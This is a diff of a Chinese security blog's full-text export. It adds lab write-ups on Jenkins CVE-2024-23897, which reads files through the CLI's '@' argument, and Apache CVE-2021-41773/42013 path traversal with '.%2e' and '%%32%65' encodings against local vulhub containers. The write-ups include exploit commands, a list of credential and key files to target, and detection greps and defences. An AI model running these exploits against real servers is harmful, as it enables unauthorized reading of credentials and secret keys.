@@ -2,10 +2,139 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 208 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 209 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
+
+---
+## Jenkins CLI 任意文件读：错误信息把 /etc/passwd 吐出来了
+
+- URL: https://www.souljian.cn/p/jenkins-cve-2024-23897-file-read/
+- 分类: 漏洞
+- 标签: Jenkins、任意文件读取、CVE-2024-23897、漏洞复现
+- 发布: 2026-12-04 / 更新: 2026-12-04
+- 摘要: 实测 vulhub/jenkins:2.441 的 CVE-2024-23897：不需要登录，用官方 CLI 的 @ 前缀参数，让报错信息把服务器文件一行行读出来。
+
+
+## 实测：报错信息就是读取通道
+
+**靶标：`vulhub/jenkins:2.441`，映射 `8095:8080`。**
+
+### 一、先确认能匿名访问 CLI
+
+```text
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8095/
+200
+$ curl -s -o /dev/null -w "%{http_code}\n" http://127.0.0.1:8095/jnlpJars/jenkins-cli.jar
+200
+```
+
+**`jenkins-cli.jar` 是 Jenkins 自带的官方客户端，不需要登录就能下载**——**这一步很多人不知道，它直接降低了利用门槛。**
+
+```bash
+curl -O http://127.0.0.1:8095/jnlpJars/jenkins-cli.jar     # 3.5M
+```
+
+### 二、用一个 `@` 前缀读文件
+
+Jenkins CLI 的部分命令支持 `@文件路径` 语法（把文件内容当参数）。**漏洞点在于：文件不存在或参数过多时，报错信息会回显文件内容。**
+
+```bash
+java -jar jenkins-cli.jar -s http://127.0.0.1:8095/ -http help "@/etc/passwd"
+```
+
+```text
+ERROR: Too many arguments: daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+java -jar jenkins-cli.jar help [COMMAND]
+Lists all the available commands or a detailed description of single command.
+ COMMAND : Name of the command (default: root:x:0:0:root:/root:/bin/bash)
+```
+
+**两行 `/etc/passwd` 出现在报错里：`root:x:0:0...` 和 `daemon:x:1:1...`。**
+
+**没有登录、没有 token、没有任何凭据。**
+
+### 三、为什么是"一行一行"读
+
+**报错只回显"第一个参数"和"默认值"，也就是文件的第 1 行和第 2 行。**
+
+**要读更多行，得换命令或用其他参数位：**
+
+| 命令 | 读第几行 |
+|---|---|
+| `help @file` | 第 1、2 行 |
+| `who-am-i @file` | 第 2 行 |
+| `connect-node @file` | 多行（每个节点名一行） |
+
+**判据：`ERROR: Too many arguments:` 后面跟的那串，就是文件内容。**
+
+### 四、中文和特殊字符会变成 `✕`
+
+**Jenkins CLI 用 UTF-8 传输，遇到非法字节会替换成 `✕`（U+2715）。**
+
+**所以这个洞读二进制文件（密钥、证书）基本无效，读文本配置（`/etc/passwd`、`credentials.xml`、`config.xml`）才有效。**
+
+**这一点决定了它的真实危害**：**读不了私钥，但能读 `credentials.xml` 里的密文和 `jenkins.xml` 里的路径。**
+
+### 五、危害评估
+
+| 能读 | 后果 |
+|---|---|
+| `/etc/passwd` | 用户名枚举 |
+| **`$JENKINS_HOME/credentials.xml`** | 凭据密文（可离线解密，若主密钥也泄露） |
+| **`$JENKINS_HOME/config.xml`** | 内部地址、代理配置 |
+| `secrets/master.key` | **主密钥（配合 credentials.xml 直接解密所有凭据）** |
+
+**最后一行是关键**：**CVE-2024-23897 之所以被评 9.8，是因为"读文件"能升级成"读密钥再解密凭据"。**
+
+### 六、判据（三步确认）
+
+```bash
+# 1. CLI 能匿名访问
+java -jar jenkins-cli.jar -s http://target/ help        # 不报 401 就是通的
+# 2. @ 前缀能读文件
+java -jar jenkins-cli.jar -s http://target/ help "@/etc/passwd"
+# 3. 报错里出现 root:x:0:0
+```
+
+**第 2 步返回 `ERROR: Too many arguments:` 且带文件内容 = 可利用。**
+
+### 七、影响版本
+
+| 版本 | 状态 |
+|---|---|
+| **≤ 2.441**（每周版） | 受影响 |
+| **≤ 2.426.2**（LTS） | 受影响 |
+| 2.442 / 2.426.3 | 修复 |
+
+**判据：`curl -sI http://target/ | grep -i "X-Jenkins"` 拿到版本号。**
+
+### 八、检测
+
+| 观察点 | 特征 |
+|---|---|
+| **CLI 请求** | `POST /cli?remoting=false`，带 `X-Jenkins-CLI-Port` |
+| **参数内容** | 命令行参数里出现 `@/etc/`、`@../` |
+| **匿名 CLI** | 未认证会话调用 `help`/`who-am-i` |
+| **审计日志** | `hudson.cli.CLICommand` 异常 |
+
+**第一条最直接**：**Jenkins 的 CLI 走 `POST /cli`，正常业务几乎不用这个端点。**
+
+### 九、防御
+
+| 措施 | 说明 |
+|---|---|
+| **升级 2.442 / 2.426.3** | 官方修复 |
+| **关闭匿名读** | `Manage Jenkins → Security → 取消 Anonymous Read` |
+| **禁用 CLI** | 不用就关（`jenkins.CLI.disabled=true`） |
+| **WAF 拦 `@`** | 参数里出现 `@/` 直接拒 |
+
+**第三条最彻底**：**不用 CLI 就关掉，这个洞根本不存在。**
+
+### 十、一句话
+
+**这个洞最有意思的地方是"利用原语是报错"**——**不是命令执行、不是反序列化，就是一句 `Too many arguments`，把文件内容当参数打了出来。**
 
 ---
 ## 同一台靶标，四个工具：谁发现了什么，谁在骗你
@@ -337,13 +466,13 @@ $ curl -o /dev/null -w "%{http_code}" http://127.0.0.1:8081/
 **最后一条经验**：内网环境里最值得先做的不是"配加速器"，而是**跑通一条最小的 `docker pull alpine`**——它同时验证了 DNS、出口、代理、daemon 配置四件事。
 
 ---
-## Apache 2.4.49 路径穿越：两个前提，缺一不可
+## Apache 路径穿越：2.4.49 与 2.4.50 各打一次
 
 - URL: https://www.souljian.cn/p/apache-cve-2021-41773-traversal/
 - 分类: 漏洞
 - 标签: Apache、路径穿越、CVE-2021-41773、漏洞复现
 - 发布: 2026-12-04 / 更新: 2026-12-04
-- 摘要: 实测 vulhub/httpd:2.4.49 —— 默认 403，加上 Require all granted 后读出 /etc/passwd；以及 curl 不加 --path-as-is 会假失败。
+- 摘要: 实测两版 Apache：2.4.49 用 .%2e 读到 /etc/passwd，2.4.50 修了它却被 %%32%65 双重编码绕过。两版都卡在同一个前提上。
 
 
 ## 实测：默认配置下打不通，改一行就通了
@@ -465,6 +594,106 @@ curl -s --path-as-is "http://target/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd" | he
 
 **第二条是核心**：**这次能打通，完全是因为我把默认的 denied 改成了 granted——现实中的入侵，往往也是"某个运维为了方便"改了这一行。**
 
+## 补充实测：2.4.50 修掉了 41773，但双重编码又绕过去了
+
+**上一篇（CVE-2021-41773）在 2.4.49 上验证了 `.%2e` 穿越。这篇换成 2.4.50——官方的修复版本，再打一次。**
+
+### 一、版本确认
+
+```text
+$ curl -sI http://127.0.0.1:8094/ | grep -i server
+Server: Apache/2.4.50 (Unix)
+```
+
+**2.4.50 是 `CVE-2021-41773` 的修复版**，按官方说法 `.%2e` 这条路应该被堵死。
+
+### 二、同样的前提：`</>` 必须 `Require all granted`
+
+**默认配置下 `</>` 是 `denied`，任何穿越都是 403**——**这一步和 2.4.49 完全一样，先补上：**
+
+```bash
+docker exec v-httpd50 sed -i '0,/Require all denied/s//Require all granted/' \
+  /usr/local/apache2/conf/httpd.conf
+docker restart v-httpd50
+```
+
+**这条再次说明：**`Require all denied` 才是第一道、也是最有效的防线**，版本补丁只是第二道。**
+
+### 三、单编码：被修掉了
+
+```text
+$ curl --path-as-is "http://127.0.0.1:8094/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd"
+400
+```
+
+**`400 Bad Request`，不是 403——这是"请求被判定为畸形"，说明 2.4.50 在解析阶段就把 `.%2e` 拦下来了。**
+
+**判据有变化**：2.4.49 上是 403（目录未授权），2.4.50 上是 **400（请求非法）**。**同一个 URL 两种错误码，正好标出"补丁生效了"。**
+
+### 四、双重编码：`%%32%65`
+
+```text
+$ curl --path-as-is "http://127.0.0.1:8094/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/etc/passwd
+200
+
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+```
+
+**200，文件读出来了。**
+
+**`%%32%65` 是 `%2e` 的再编码**：`%32` 是字符 `2`、`%65` 是字符 `e`，`%%32%65` 解码一次变成 `%2e`，再解码一次才是 `.`。
+
+**2.4.50 的修复只处理了一层解码，第二层没处理**——这就是 `CVE-2021-42013`。
+
+### 五、一张表看清两版差别
+
+| 请求 | 2.4.49 | 2.4.50 |
+|---|---|---|
+| `.%2e` 单编码 | **200**（读到了 passwd） | **400**（被拒） |
+| `%%32%65` 双重编码 | 未测 | **200**（读到了 passwd） |
+| `</>` 为 `denied`（默认） | 403 | 403 |
+
+**两版都需要 "`</>` 是 granted" 这个前提**——**这也是为什么现实中真正被打穿的多是"为了图省事关了目录限制"的机器。**
+
+### 六、编码层数怎么判断
+
+**不用猜，逐层加：**
+
+```bash
+# 第 1 层
+.../cgi-bin/.%2e/.%2e/etc/passwd          → 400（被拦）
+# 第 2 层
+.../cgi-bin/%%32%65%%32%65/etc/passwd     → 200（绕过）
+```
+
+**判据：**如果第 1 层返回 400/403、第 2 层返回 200，就说明"补丁只修了一层"。**
+
+**这个思路不限于 Apache**——**任何"双解码"（WAF 解一次、后端再解一次）的差异都可以这样逐层试出来。**
+
+### 七、修复
+
+| 版本 | 状态 |
+|---|---|
+| 2.4.49 | 受 41773 影响 |
+| 2.4.50 | 修 41773，但受 42013 影响 |
+| **2.4.51+** | 两个都修 |
+
+**升级到 2.4.51 及以上；同时确认 `</>` 保持 `Require all denied`。**
+
+### 八、检测
+
+```bash
+# 一条规则覆盖两版：URL 里出现 .%2e 或 %%32%65
+grep -Ei "(\.%2e|%%32%65|\.%252e)" access.log
+```
+
+**`%252e` 是 `%2e` 的 URL 编码形态，日志里常见——三种写法一起匹配，才能同时覆盖 41773 和 42013。**
+
+### 九、一句话
+
+**"升级到修复版"不等于"安全"**：**2.4.50 修了 41773，但同一类缺陷换了层编码就绕过去了。真正的修复是把"目录授权"和"路径规范化"两件事都做对——而 `Require all denied` 这条默认配置，比版本号更早挡住攻击。**
 
 ---
 ## Elasticsearch 未授权：不用登录就能写数据
